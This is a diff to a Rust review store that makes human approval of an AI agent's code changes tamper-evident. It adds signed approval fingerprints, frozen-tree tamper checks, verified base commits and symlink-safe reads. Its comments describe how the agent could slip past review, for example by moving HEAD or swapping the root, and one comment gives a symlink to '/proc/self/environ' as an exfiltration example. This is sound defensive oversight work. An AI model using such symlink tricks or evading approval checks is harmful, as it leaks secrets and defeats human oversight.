@@ -10,17 +10,20 @@
 //! `state.json`, `baseline/` + `baseline.json`, `revs/rev-<N>/{rev.json, tree/, DIFF.patch}`.
 //! Approve / reject are driven only by the HTTP surface, never by MCP tools.
 
+use crate::beneath;
 use crate::diff_engine::{self, DiffFile, DiffLine, DiffStats, PatchPiece};
+use crate::git_base::BaseFile;
 use crate::ir::{IrGraph, MemoryConstraintSpec, NodeKind};
 use crate::memory::{MemOpRecord, MemoryLedger};
 use crate::snapshot::SnapshotMeta;
 use serde::{Deserialize, Serialize};
 use serde_json::{json, Value};
-use std::collections::{BTreeMap, BTreeSet};
+use std::collections::{BTreeMap, BTreeSet, HashMap};
 use std::fs;
-use std::io::Write;
+use std::io::Read as _;
 use std::path::{Component, Path, PathBuf};
-use std::process::{Command, Stdio};
+#[cfg(test)]
+use std::process::Command;
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
 pub const TOUCH_DEBOUNCE: Duration = Duration::from_millis(400);
@@ -253,6 +256,26 @@ pub struct RevisionBrief {
     /// Human decision note (approve note or reject reason); kept out of the constraint list.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub note: Option<String>,
+    /// Fingerprint of the change set Commit would export for this revision
+    /// (`human_sig::approval_tree_hash`), computed when it was frozen. The app signs it
+    /// when the person approves (#782).
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub tree_sha256: Option<String>,
+    /// For an approved revision in `GET /api/review`: whether a stored approval signed by
+    /// the desktop app's key covers it. Derived on every view, never trusted from disk;
+    /// `false` means Commit will refuse until the person approves it again.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub signed: Option<bool>,
+}
+
+/// The base commit of a review diff (#782).
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct BaseCommit {
+    pub sha: String,
+    /// First line of its message, read from the verified commit object; empty when the
+    /// commit could not be read and verified (`base_unverified`).
+    #[serde(default)]
+    pub subject: String,
 }
 
 #[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
@@ -264,6 +287,34 @@ pub struct ProjectionView {
     pub updated_at_unix_ms: u64,
     pub ir_version: u32,
     pub tree_hash: String,
+    /// Fingerprint of the change set shown (the revision's, or the working tree's at
+    /// revision 0) that the app signs on approve (#782). Computed for this response from
+    /// the same bytes its diff shows, each read once; never the recorded value. Empty
+    /// when it cannot be computed or the revision is `tree_tampered`.
+    #[serde(default, skip_serializing_if = "String::is_empty")]
+    pub tree_sha256: String,
+    /// The diff shows a stored revision's frozen tree (`false`: the working tree).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub frozen: bool,
+    /// The revision's frozen files do not match the fingerprint recorded when it was
+    /// proposed: they changed afterwards. The app offers no signing for it (#782).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub tree_tampered: bool,
+    /// The old side could not be read from the base commit's git objects and verified,
+    /// so the diff cannot be shown as "base commit -> this tree": nothing is offered for
+    /// signing (#782).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub base_unverified: bool,
+    /// The working tree on screen was read without git's list of paths (git timed out or
+    /// failed), so gitignored files may be in it: nothing is offered for signing (#782).
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub git_unavailable: bool,
+    /// The commit the change set is committed onto (#782): the project's git HEAD when
+    /// the review started (or when it moved before the first proposal). The agent can
+    /// move HEAD, so the pane shows it next to Approve, and the host refuses Commit unless
+    /// it is the target branch's head or an ancestor of it.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub base_commit: Option<BaseCommit>,
     pub working_tree_dirty: bool,
     pub changed_since_proposed: Vec<String>,
     pub scope: DiffScope,
@@ -333,8 +384,20 @@ impl ReviewError {
 
 impl From<std::io::Error> for ReviewError {
     fn from(e: std::io::Error) -> Self {
+        if beneath::is_replaced(&e) {
+            return root_replaced(&e.to_string());
+        }
         Self::internal(e.to_string())
     }
+}
+
+/// A directory the review reads from was replaced by a symlink or another directory
+/// (#782): nothing is read or shown from it, and nothing can be proposed or signed.
+fn root_replaced(what: &str) -> ReviewError {
+    ReviewError::conflict(json!({
+        "reason": "root_replaced",
+        "error": format!("{what}; nothing is read from it until the original is back"),
+    }))
 }
 
 impl From<anyhow::Error> for ReviewError {
@@ -385,6 +448,11 @@ fn changed_paths(a: &Manifest, b: &Manifest) -> Vec<String> {
 struct SessionState {
     project_id: String,
     root: PathBuf,
+    /// The root directory's identity when the review was registered (#782): every read
+    /// of the project checks it, so a symlink or another directory put in the root's
+    /// place is never read.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    root_id: Option<beneath::DirId>,
     git_head: Option<String>,
     baseline_at_ms: u64,
     #[serde(default)]
@@ -418,6 +486,9 @@ struct RevisionRecord {
     memory_ops: Vec<MemOpRecord>,
     #[serde(default, skip_serializing_if = "Option::is_none")]
     resolution: Option<Resolution>,
+    /// See `RevisionBrief::tree_sha256`.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    tree_sha256: Option<String>,
     ir_version: u32,
     #[serde(default)]
     ir_nodes: BTreeMap<String, u64>,
@@ -432,6 +503,43 @@ struct Session {
     revs: BTreeMap<u32, RevisionRecord>,
 }
 
+impl Session {
+    /// The project root, where every read of the project starts (`crate::beneath`).
+    fn root_base(&self) -> beneath::Base<'_> {
+        beneath::Base::root(&self.state.root, self.state.root_id)
+    }
+}
+
+/// The review store's `projects/` directory and the path of `sub` below it for the
+/// session directory `dir` (`projects/<id>`): store reads start at `projects/` and follow
+/// no symlink below it (#782).
+fn store_sub(dir: &Path, sub: &str) -> (PathBuf, String) {
+    let projects = dir.parent().map(Path::to_path_buf).unwrap_or_default();
+    let id = dir
+        .file_name()
+        .map(|n| n.to_string_lossy().into_owned())
+        .unwrap_or_default();
+    let sub = if sub.is_empty() {
+        id
+    } else {
+        format!("{id}/{sub}")
+    };
+    (projects, sub)
+}
+
+/// The bytes of `rel` in `sub` (`baseline`, `revs/rev-N/tree`) of the session directory
+/// `dir`; `None` when it is not a regular file there or a directory on the way was
+/// replaced by a symlink.
+fn store_read(dir: &Path, sub: &str, rel: &str) -> Option<Vec<u8>> {
+    let (projects, sub) = store_sub(dir, sub);
+    beneath::read(beneath::Base::store(&projects, &sub), rel)
+}
+
+/// Refuses a project root that a symlink or another directory replaced (#782).
+fn check_root(root: beneath::Base) -> ReviewResult<()> {
+    beneath::check(root).map_err(ReviewError::from)
+}
+
 struct LiveTree {
     manifest: Manifest,
     tree_hash: String,
@@ -439,6 +547,10 @@ struct LiveTree {
     /// Wall time of the scan that built `manifest`; stretches the cache TTL on slow mounts.
     scan_cost: Duration,
     changed_at_ms: u64,
+    /// The project has a base commit but git could not list its paths (#782): the scan
+    /// read the whole tree, gitignored files included, so nothing is offered for signing
+    /// and nothing can be proposed from it.
+    git_unavailable: bool,
 }
 
 /// A live scan stays fresh for 4x its own cost (min 1 s, max 15 s). The scan runs under
@@ -462,6 +574,9 @@ pub struct ReviewStore {
     live: Option<LiveTree>,
     dirty: bool,
     touch_gen: u64,
+    /// The desktop app's public key, to tell signed approvals from unsigned ones in the
+    /// view (#782). petard-host checks the same signature again before Commit.
+    human: crate::human_sig::Verifier,
 }
 
 impl ReviewStore {
@@ -485,7 +600,13 @@ impl ReviewStore {
             live: None,
             dirty: true,
             touch_gen: 0,
+            human: crate::human_sig::Verifier::new(None),
         }
+    }
+
+    /// `PETARD_HUMAN_PUBKEY`, read once at startup.
+    pub fn set_human_key(&mut self, pubkey_hex: Option<&str>) {
+        self.human = crate::human_sig::Verifier::new(pubkey_hex);
     }
 
     /// Clears the active review session and removes `/review/projects/active.json`.
@@ -567,7 +688,8 @@ impl ReviewStore {
         ir: &IrGraph,
     ) -> ReviewResult<Value> {
         let project_id = sanitize_project_id(project_id)?;
-        let root = self.validate_root(root)?;
+        let (root, root_id) = self.validate_root(root)?;
+        let root_base = beneath::Base::root(&root, Some(root_id));
         let git_head = git_head.map(str::trim).filter(|s| !s.is_empty());
         if let Some(head) = git_head {
             validate_git_rev(head)?;
@@ -581,6 +703,7 @@ impl ReviewStore {
                 .is_some_and(|s| s.state.root == root);
         let session = if existing_same_root {
             let mut s = self.load_session(&project_id)?;
+            s.state.root_id = Some(root_id);
             if s.state.git_head.is_none() {
                 s.state.git_head = git_head.map(str::to_string);
             }
@@ -590,7 +713,7 @@ impl ReviewStore {
                     .or_else(|| read_git_head(&root))
                 {
                     if s.state.git_head.as_deref() != Some(head.as_str()) {
-                        let (baseline, source) = capture_baseline(&dir, &root, Some(&head))?;
+                        let (baseline, source) = capture_baseline(&dir, root_base, Some(&head))?;
                         write_json(&dir.join("baseline.json"), &baseline)?;
                         s.baseline_hash = tree_hash(&baseline);
                         s.baseline = baseline;
@@ -606,13 +729,14 @@ impl ReviewStore {
                 let _ = fs::remove_dir_all(&dir);
             }
             fs::create_dir_all(&dir)?;
-            let (baseline, source) = capture_baseline(&dir, &root, git_head)?;
+            let (baseline, source) = capture_baseline(&dir, root_base, git_head)?;
             write_json(&dir.join("baseline.json"), &baseline)?;
             Session {
                 baseline_hash: tree_hash(&baseline),
                 state: SessionState {
                     project_id: project_id.clone(),
                     root: root.clone(),
+                    root_id: Some(root_id),
                     git_head: git_head.map(str::to_string),
                     baseline_at_ms: now_ms(),
                     baseline_source: source,
@@ -650,7 +774,10 @@ impl ReviewStore {
         Ok(summary)
     }
 
-    fn validate_root(&self, root: &Path) -> ReviewResult<PathBuf> {
+    /// The root and its identity. It must be an existing directory inside the workspace
+    /// reached with no symlink below the workspace (#782): a root that is, or passes
+    /// through, a symlink could stand for anything control can read.
+    fn validate_root(&self, root: &Path) -> ReviewResult<(PathBuf, beneath::DirId)> {
         if !root.is_absolute() || root.components().any(|c| matches!(c, Component::ParentDir)) {
             return Err(ReviewError::bad_request(
                 "root must be an absolute path without '..'",
@@ -668,7 +795,19 @@ impl ReviewStore {
                 root.display()
             )));
         }
-        Ok(root.to_path_buf())
+        let canonical = fs::canonicalize(root)?;
+        let workspace =
+            fs::canonicalize(&self.workspace).unwrap_or_else(|_| self.workspace.clone());
+        let below = root.strip_prefix(&self.workspace).unwrap_or(root);
+        if canonical != workspace.join(below) {
+            return Err(ReviewError::bad_request(format!(
+                "root must not be or pass through a symlink below the workspace: {} is {}",
+                root.display(),
+                canonical.display()
+            )));
+        }
+        let id = beneath::dir_id(root)?;
+        Ok((root.to_path_buf(), id))
     }
 
     fn status(&self) -> ProjectionStatus {
@@ -720,7 +859,7 @@ impl ReviewStore {
             return Ok(false);
         }
         let (baseline, source) =
-            capture_baseline(&session.dir, &session.state.root, Some(&live_head))?;
+            capture_baseline(&session.dir, session.root_base(), Some(&live_head))?;
         write_json(&session.dir.join("baseline.json"), &baseline)?;
         session.baseline_hash = tree_hash(&baseline);
         session.baseline = baseline;
@@ -735,9 +874,12 @@ impl ReviewStore {
 
     /// Rescan the live project tree (cached unless dirty, stale, or forced) and re-derive status.
     pub fn refresh_live(&mut self, force: bool) -> ReviewResult<()> {
-        if self.session.is_none() {
+        let Some(session) = self.session.as_ref() else {
             return Ok(());
-        }
+        };
+        // Before anything else (git included) touches the root, and on every call, cached
+        // or not: a replaced root fails every view, patch, export and proposal (#782).
+        check_root(session.root_base())?;
         let fresh = self
             .live
             .as_ref()
@@ -756,9 +898,17 @@ impl ReviewStore {
             return Ok(());
         };
         let started = Instant::now();
-        let manifest = match git_live_manifest(session) {
-            Some(manifest) => manifest,
-            None => scan_tree(&session.state.root)?,
+        let (manifest, git_unavailable) = match git_live_manifest(session) {
+            Some(manifest) => (manifest, false),
+            // A project without a repository has no ignore rules to apply (and nothing
+            // to commit onto). One whose git did not answer, or whose baseline came from
+            // git and whose `.git` is now gone or unreadable, may hold ignored files.
+            None => (
+                scan_tree(session.root_base())?,
+                session.state.baseline_source == "git"
+                    || (session.state.git_head.is_some()
+                        && session.state.root.join(".git").exists()),
+            ),
         };
         let scan_cost = started.elapsed();
         let hash = tree_hash(&manifest);
@@ -788,6 +938,7 @@ impl ReviewStore {
             scanned_at: Instant::now(),
             scan_cost,
             changed_at_ms,
+            git_unavailable,
         });
         self.dirty = false;
         Ok(())
@@ -852,6 +1003,13 @@ impl ReviewStore {
             let _ = self.sync_baseline_to_git_head()?;
         }
         self.refresh_live(true)?;
+        if self.live.as_ref().is_some_and(|l| l.git_unavailable) {
+            return Err(ReviewError::conflict(json!({
+                "reason": "git_unavailable",
+                "error": "git could not list the project's paths, so the working tree \
+                          cannot be told apart from gitignored files; nothing is frozen",
+            })));
+        }
         if skip_grounding {
             let live = self.live.as_ref().expect("refreshed");
             let session = self.session.as_ref().expect("session");
@@ -893,7 +1051,7 @@ impl ReviewStore {
         fs::create_dir_all(&tree)?;
         for path in changed_paths(&session.baseline, &live.manifest) {
             if live.manifest.contains_key(&path) {
-                copy_rel(&session.state.root, &tree, &path)?;
+                copy_rel(session.root_base(), &tree, &path)?;
             }
         }
         let files = diff_trees(
@@ -902,6 +1060,8 @@ impl ReviewStore {
             TreeRef::Baseline,
             TreeRef::Live,
             &live.manifest,
+            None,
+            None,
         );
         let stats = DiffStats::of(&files);
         let (patch, _) = patch_trees(session, TreeRef::Baseline, TreeRef::Live, &live.manifest);
@@ -945,11 +1105,15 @@ impl ReviewStore {
             evidence_ops,
             memory_ops: persisted_mem_ops,
             resolution: None,
+            tree_sha256: None,
             ir_version: ir.version,
             ir_nodes: ir_node_map(ir),
             stats,
         };
         apply_propose_args(&mut rec, args);
+        // The fingerprint the person will sign: read back from the frozen tree itself.
+        session.revs.insert(n, rec.clone());
+        rec.tree_sha256 = change_set_hash(session, TreeRef::Rev(n), &live.manifest);
         if !rec.memory_ops.is_empty() {
             write_json(&dir.join("memory_ops.json"), &rec.memory_ops)?;
         }
@@ -965,6 +1129,8 @@ impl ReviewStore {
             additions: stats.additions,
             deletions: stats.deletions,
             note: None,
+            tree_sha256: rec.tree_sha256.clone(),
+            signed: None,
         });
         write_json(&session.dir.join("state.json"), &session.state)?;
         let out = propose_summary(session, &rec, false);
@@ -992,6 +1158,8 @@ impl ReviewStore {
         q: ViewQuery,
         if_none_match: Option<&str>,
     ) -> ReviewResult<Option<ProjectionView>> {
+        // One git budget for the whole view (#782).
+        let _git_budget = crate::git_base::view_budget();
         if self.session.is_none() {
             let tag = etag(0, ProjectionStatus::Idle, "");
             if if_none_match == Some(tag.as_str()) {
@@ -1047,13 +1215,80 @@ impl ReviewStore {
             TreeRef::Rev(n) => history_status(&session.state.history, n),
             _ => status_now,
         };
-        let current_etag = etag(revision, status, &tree_hash);
+        // One read of every byte this response shows and fingerprints (#782): the diff
+        // and the fingerprint are built from the same copy, and the etag covers it, so a
+        // swapped frozen file is a new response, never a 304 over the old diff.
+        let target_manifest = manifest_of(session, target, &live.manifest);
+        let base_manifest = manifest_of(session, base, &live.manifest);
+        let mut shown_paths: BTreeSet<String> = changed_paths(&session.baseline, target_manifest)
+            .into_iter()
+            .collect();
+        shown_paths.extend(changed_paths(base_manifest, target_manifest));
+        let target_bytes = read_tree_bytes(session, target, target_manifest, &shown_paths);
+        let links = safe_symlinks(&session.state.root);
+        let computed = fingerprint_of(session, target_manifest, &target_bytes, &links);
+        let tree_tampered = record
+            .and_then(|r| r.tree_sha256.as_ref())
+            .is_some_and(|recorded| Some(recorded) != computed.as_ref());
+        let git_unavailable = matches!(target, TreeRef::Live) && live.git_unavailable;
+        let tree_sha256 = computed
+            .filter(|_| !tree_tampered && !git_unavailable)
+            .unwrap_or_default();
+        let current_etag = view_etag(revision, status, &tree_hash, &tree_sha256, tree_tampered);
         if if_none_match == Some(current_etag.as_str()) {
             return Ok(None);
         }
 
-        let target_manifest = manifest_of(session, target, &live.manifest);
-        let files = diff_trees(session, Some(&live.manifest), base, target, target_manifest);
+        // The old side of the whole change set is the base commit's tree, read from git
+        // and verified, never the agent-writable baseline copy: the diff is exactly
+        // "base commit -> signed tree", which is what Commit creates (#782). Without a
+        // base commit nothing can be committed; if it cannot be read and verified, the
+        // view offers nothing to sign.
+        let git_old = match (base, session.state.git_head.as_deref()) {
+            (TreeRef::Baseline, Some(head)) => {
+                let link_paths: Vec<String> = exported_links(session, target_manifest, &links)
+                    .map(|l| l.rel.clone())
+                    .collect();
+                crate::git_base::read_base_files(
+                    &session.state.root,
+                    head,
+                    shown_paths.iter().chain(link_paths.iter()),
+                )
+                .ok_or(())
+            }
+            _ => Err(()),
+        };
+        let base_unverified = matches!(base, TreeRef::Baseline)
+            && session.state.git_head.is_some()
+            && git_old.is_err();
+        let base_commit = session.state.git_head.as_ref().map(|sha| BaseCommit {
+            sha: sha.clone(),
+            subject: git_old
+                .as_ref()
+                .map(|read| read.subject.clone())
+                .unwrap_or_default(),
+        });
+        let git_old = git_old.ok().map(|read| read.files);
+        let tree_sha256 = if base_unverified {
+            String::new()
+        } else {
+            tree_sha256
+        };
+        let mut files = diff_trees(
+            session,
+            Some(&live.manifest),
+            base,
+            target,
+            target_manifest,
+            Some(&target_bytes),
+            git_old.as_ref(),
+        );
+        files.extend(symlink_files(
+            session,
+            target_manifest,
+            &links,
+            git_old.as_ref(),
+        ));
         let stats = DiffStats::of(&files);
         let latest_rec = session.revs.get(&latest);
         let working_tree_dirty = latest_rec.is_some_and(|r| r.tree_hash != live.tree_hash);
@@ -1073,6 +1308,19 @@ impl ReviewStore {
             _ => &session.state.baseline_ir,
         };
         let updated_at_unix_ms = record.map(|r| r.at_ms).unwrap_or(live.changed_at_ms);
+        let frozen = matches!(target, TreeRef::Rev(_));
+        let mut history = session.state.history.clone();
+        for h in &mut history {
+            // Derived here, never read back from `state.json` (#782).
+            h.signed = None;
+            if h.status == ProjectionStatus::Approved {
+                h.signed = Some(self.approval_signed(h.rev));
+            }
+            // Only a fingerprint this response computed from the bytes it shows is listed:
+            // the shown revision's. A recorded one is never passed on unverified.
+            h.tree_sha256 = (frozen && h.rev == revision && !tree_sha256.is_empty())
+                .then(|| tree_sha256.clone());
+        }
         Ok(Some(ProjectionView {
             project_id: session.state.project_id.clone(),
             revision,
@@ -1082,6 +1330,12 @@ impl ReviewStore {
             // A stored revision reports the IR version it was projected at, not the live one.
             ir_version: record.map(|r| r.ir_version).unwrap_or(ir.version),
             tree_hash,
+            tree_sha256,
+            frozen,
+            tree_tampered,
+            base_unverified,
+            git_unavailable,
+            base_commit,
             working_tree_dirty,
             changed_since_proposed,
             scope: q.scope,
@@ -1096,15 +1350,27 @@ impl ReviewStore {
             tests,
             snapshots: snapshots(),
             constraints: constraint_items(ir, Some(project_id)),
-            history: session.state.history.clone(),
+            history,
         }))
     }
 
     /// `POST /api/review/approve`: only the latest proposed revision whose frozen tree still
     /// matches the working tree. Returns the host feedback payload.
-    pub fn approve(&mut self, revision: u32, note: Option<&str>) -> ReviewResult<Value> {
+    ///
+    /// `approval` is the person's signed request (`human_sig::stored_approval`); its body
+    /// must name this project and the fingerprint of the revision as it is now, and it is
+    /// kept with the revision as the proof Commit checks (#782). An approved revision with
+    /// no valid stored approval (approved before approvals were signed) can be approved
+    /// again with one.
+    pub fn approve(
+        &mut self,
+        revision: u32,
+        note: Option<&str>,
+        approval: Option<&Value>,
+    ) -> ReviewResult<Value> {
         self.require_session()?;
         self.refresh_live(true)?;
+        let reapprove = approval.is_some() && !self.approval_signed(revision);
         let live = self.live.as_ref().expect("refreshed");
         let session = self.session.as_mut().expect("session");
         let latest = session.state.latest_rev;
@@ -1120,13 +1386,18 @@ impl ReviewStore {
             return Err(stale(changed_paths(&rec.manifest, &live.manifest)));
         }
         let current = history_status(&session.state.history, latest);
-        if current != ProjectionStatus::Proposed {
+        if current != ProjectionStatus::Proposed
+            && !(reapprove && current == ProjectionStatus::Approved)
+        {
             return Err(not_proposed(latest, current));
         }
         if rec.tree_hash != live.tree_hash {
             return Err(stale(changed_paths(&rec.manifest, &live.manifest)));
         }
-        self.finish_approve(revision, note, false, &[])
+        if let Some(approval) = approval {
+            check_signed_tree(session, approval, TreeRef::Rev(latest), &live.manifest)?;
+        }
+        self.finish_approve(revision, note, false, &[], approval)
     }
 
     /// Human override of the project and approve gates.
@@ -1135,11 +1406,16 @@ impl ReviewStore {
     /// and a live tree with no revision yet when evidence is empty or a Test
     /// failed. Still refuses `empty_diff`, `not_proposed`, `no_session`, and a
     /// revision that is not the latest.
+    ///
+    /// `approval` as for [`Self::approve`]. At revision 0 its fingerprint must be the
+    /// working tree's: checked before the tree is frozen, and again on the frozen
+    /// revision 1, which stays proposed if the two differ.
     pub fn force_approve(
         &mut self,
         ir: &IrGraph,
         revision: Option<u32>,
         note: Option<&str>,
+        approval: Option<&Value>,
     ) -> ReviewResult<Value> {
         self.require_session()?;
         self.refresh_live(true)?;
@@ -1153,13 +1429,21 @@ impl ReviewStore {
                     "changed_files": [],
                 })));
             }
-            return self.force_approve_live(ir, note);
+            if let Some(approval) = approval {
+                let live = self.live.as_ref().expect("refreshed");
+                let session = self.session.as_ref().expect("session");
+                check_signed_tree(session, approval, TreeRef::Live, &live.manifest)?;
+            }
+            return self.force_approve_live(ir, note, approval);
         }
+        let reapprove = approval.is_some() && !self.approval_signed(latest);
         let current = history_status(
             &self.session.as_ref().expect("session").state.history,
             latest,
         );
-        if current != ProjectionStatus::Proposed {
+        if current != ProjectionStatus::Proposed
+            && !(reapprove && current == ProjectionStatus::Approved)
+        {
             return Err(not_proposed(latest, current));
         }
         if revision.is_some_and(|asked| asked != latest) {
@@ -1186,12 +1470,22 @@ impl ReviewStore {
             .expect("latest rev")
             .tree_hash
             .clone();
+        if let Some(approval) = approval {
+            let live = self.live.as_ref().expect("refreshed");
+            let session = self.session.as_ref().expect("session");
+            check_signed_tree(session, approval, TreeRef::Rev(latest), &live.manifest)?;
+        }
         let overrides: &[&str] = if frozen != live_hash { &["stale"] } else { &[] };
-        self.finish_approve(latest, note, true, overrides)
+        self.finish_approve(latest, note, true, overrides, approval)
     }
 
     /// Freeze the live tree and approve it, skipping evidence and failing-test checks.
-    fn force_approve_live(&mut self, ir: &IrGraph, note: Option<&str>) -> ReviewResult<Value> {
+    fn force_approve_live(
+        &mut self,
+        ir: &IrGraph,
+        note: Option<&str>,
+        approval: Option<&Value>,
+    ) -> ReviewResult<Value> {
         let live_hash = self.live.as_ref().expect("refreshed").tree_hash.clone();
         let project_id = self
             .session
@@ -1211,11 +1505,33 @@ impl ReviewStore {
         };
         let created = self.propose_inner(ir, &[], &args, None, true)?;
         let rev = created["revision"].as_u64().unwrap_or(0) as u32;
+        if let Some(approval) = approval {
+            // The tree may have moved between the check above and the freeze: the frozen
+            // revision must be exactly what was shown, else it stays proposed for review.
+            let live = self.live.as_ref().expect("refreshed");
+            let session = self.session.as_ref().expect("session");
+            check_signed_tree(session, approval, TreeRef::Rev(rev), &live.manifest)?;
+        }
         let mut overrides = vec!["empty_evidence"];
         if !failing.is_empty() {
             overrides.push("failing_tests");
         }
-        self.finish_approve(rev, note, true, &overrides)
+        self.finish_approve(rev, note, true, &overrides, approval)
+    }
+
+    /// Whether revision `n` has a stored approval signed by the desktop app's key that
+    /// names this project, `n` and the fingerprint recorded when `n` was frozen.
+    fn approval_signed(&self, n: u32) -> bool {
+        let Some(session) = self.session.as_ref() else {
+            return false;
+        };
+        let Some(hash) = frozen_fingerprint(session, n) else {
+            return false;
+        };
+        let stored = read_approval(&session.dir, n);
+        self.human
+            .verify_stored_approval(&stored, &session.state.project_id, n, &hash)
+            .is_ok()
     }
 
     fn finish_approve(
@@ -1224,8 +1540,15 @@ impl ReviewStore {
         note: Option<&str>,
         forced: bool,
         overrides: &[&str],
+        approval: Option<&Value>,
     ) -> ReviewResult<Value> {
         let session = self.session.as_mut().expect("session");
+        if let Some(approval) = approval {
+            write_json(
+                &rev_dir(&session.dir, revision).join(APPROVAL_FILE),
+                approval,
+            )?;
+        }
         let note = clean_note(note);
         set_history(
             &mut session.state.history,
@@ -1353,6 +1676,8 @@ impl ReviewStore {
                 "sha256": sha256_hex(&bytes),
             }));
         }
+        // petard-host checks this signature against the files above before it commits.
+        let approval = read_approval(&session.dir, revision);
         Ok(json!({
             "ok": true,
             "revision": revision,
@@ -1360,6 +1685,7 @@ impl ReviewStore {
             "worktree_hash": frozen,
             "files": files,
             "deleted": deleted,
+            "approval": approval,
         }))
     }
 
@@ -1644,15 +1970,33 @@ fn etag(rev: u32, status: ProjectionStatus, tree_hash: &str) -> String {
     format!("{rev}:{}:{tree_hash}", status.as_str())
 }
 
+/// A view's etag also covers the fingerprint computed from the bytes it shows, so any
+/// change to those bytes (or to whether they match the recorded one) is a fresh view.
+fn view_etag(
+    rev: u32,
+    status: ProjectionStatus,
+    tree_hash: &str,
+    tree_sha256: &str,
+    tampered: bool,
+) -> String {
+    let base = etag(rev, status, tree_hash);
+    match (tree_sha256.is_empty(), tampered) {
+        (true, false) => base,
+        (_, true) => format!("{base}:{tree_sha256}:tampered"),
+        (false, false) => format!("{base}:{tree_sha256}"),
+    }
+}
+
 /// The canonical IR artifacts MCP `project` writes at the top of `review/`.
 const IR_ARTIFACTS: [&str; 2] = ["ir.json", "DIFF.ir.patch"];
 
 /// Keep a copy of the current IR artifacts with the revision they were projected for.
 fn snapshot_ir_artifacts(review_root: &Path, rev_dir: &Path) -> ReviewResult<()> {
     for name in IR_ARTIFACTS {
-        let src = review_root.join(name);
-        if src.is_file() {
-            fs::copy(&src, rev_dir.join(name))?;
+        // Read with no symlink followed (#782): the agent can write `review/`, and a link
+        // there (`ir.json -> /proc/self/environ`) must not be copied into a revision.
+        if let Some(bytes) = beneath::read(beneath::Base::plain(review_root), name) {
+            fs::write(rev_dir.join(name), bytes)?;
         }
     }
     Ok(())
@@ -1661,16 +2005,17 @@ fn snapshot_ir_artifacts(review_root: &Path, rev_dir: &Path) -> ReviewResult<()>
 /// After a delete, the top-level IR artifacts describe the revision that is now latest:
 /// its snapshot when it has one, otherwise nothing (never the deleted revision's graph).
 fn restore_ir_artifacts(review_root: &Path, session_dir: &Path, latest: u32) -> ReviewResult<()> {
-    let snapshot = (latest > 0).then(|| rev_dir(session_dir, latest));
     for name in IR_ARTIFACTS {
         let dst = review_root.join(name);
-        match snapshot
-            .as_ref()
-            .map(|d| d.join(name))
-            .filter(|p| p.is_file())
-        {
-            Some(src) => {
-                fs::copy(&src, &dst)?;
+        let snapshot = (latest > 0)
+            .then(|| store_read(session_dir, &format!("revs/rev-{latest}"), name))
+            .flatten();
+        match snapshot {
+            Some(bytes) => {
+                // Replace whatever is there (a symlink included) rather than write
+                // through it.
+                let _ = fs::remove_file(&dst);
+                fs::write(&dst, bytes)?;
             }
             None => {
                 if dst.is_file() {
@@ -1678,6 +2023,178 @@ fn restore_ir_artifacts(review_root: &Path, session_dir: &Path, latest: u32) -> 
                 }
             }
         }
+    }
+    Ok(())
+}
+
+/// The person's signed approval of a revision, kept verbatim next to `rev.json` (#782).
+const APPROVAL_FILE: &str = "approval.json";
+
+/// The stored approval of revision `n`, or `null`. Only its signature makes it count.
+fn read_approval(session_dir: &Path, n: u32) -> Value {
+    fs::read_to_string(rev_dir(session_dir, n).join(APPROVAL_FILE))
+        .ok()
+        .and_then(|raw| serde_json::from_str(&raw).ok())
+        .unwrap_or(Value::Null)
+}
+
+/// `human_sig::approval_tree_hash` of the change set `export_files` sends for tree `t`:
+/// the base commit, each path changed from the baseline with its mode and the SHA-256 of
+/// its bytes (or a deletion), and the safe symlinks export adds. `None` when a file
+/// cannot be read.
+fn change_set_hash(session: &Session, t: TreeRef, live: &Manifest) -> Option<String> {
+    let manifest = manifest_of(session, t, live);
+    let paths = changed_paths(&session.baseline, manifest);
+    let bytes = read_tree_bytes(session, t, manifest, &paths);
+    fingerprint_of(
+        session,
+        manifest,
+        &bytes,
+        &safe_symlinks(&session.state.root),
+    )
+}
+
+/// The bytes of tree `t` at `paths`, each read once: the single copy a view both diffs
+/// and fingerprints (#782). A path not in `t` (deleted) or unreadable has no entry.
+fn read_tree_bytes<'a>(
+    session: &Session,
+    t: TreeRef,
+    manifest: &Manifest,
+    paths: impl IntoIterator<Item = &'a String>,
+) -> BTreeMap<String, Vec<u8>> {
+    paths
+        .into_iter()
+        .filter(|p| manifest.contains_key(*p))
+        .filter_map(|p| read_tree_file(session, t, p).map(|b| (p.clone(), b)))
+        .collect()
+}
+
+fn git_mode(entry: &FileEntry) -> &'static str {
+    if entry.exec {
+        "100755"
+    } else {
+        "100644"
+    }
+}
+
+/// `human_sig::approval_tree_hash` of tree `manifest` from bytes already read and the
+/// safe symlinks export adds. `None` when a changed file's bytes are missing.
+fn fingerprint_of(
+    session: &Session,
+    manifest: &Manifest,
+    bytes: &BTreeMap<String, Vec<u8>>,
+    links: &[ExportLink],
+) -> Option<String> {
+    use crate::human_sig::ChangeEntry;
+    let mut entries = Vec::new();
+    for path in changed_paths(&session.baseline, manifest) {
+        let file = match manifest.get(&path) {
+            Some(entry) => Some((git_mode(entry).to_string(), sha256_hex(bytes.get(&path)?))),
+            None => None,
+        };
+        entries.push(ChangeEntry { path, file });
+    }
+    for link in exported_links(session, manifest, links) {
+        entries.push(ChangeEntry {
+            path: link.rel.clone(),
+            file: Some(("120000".to_string(), sha256_hex(link.target.as_bytes()))),
+        });
+    }
+    let base = session.state.git_head.as_deref().unwrap_or("");
+    crate::human_sig::approval_tree_hash(base, &entries).ok()
+}
+
+/// The safe symlinks export adds to tree `manifest`'s change set.
+fn exported_links<'a>(
+    session: &'a Session,
+    manifest: &'a Manifest,
+    links: &'a [ExportLink],
+) -> impl Iterator<Item = &'a ExportLink> {
+    links
+        .iter()
+        .filter(|l| !session.baseline.contains_key(&l.rel) && !manifest.contains_key(&l.rel))
+}
+
+/// The symlinks the fingerprint and export carry, shown as files whose content is the
+/// link target (as git stores them), mode `120000` (#782).
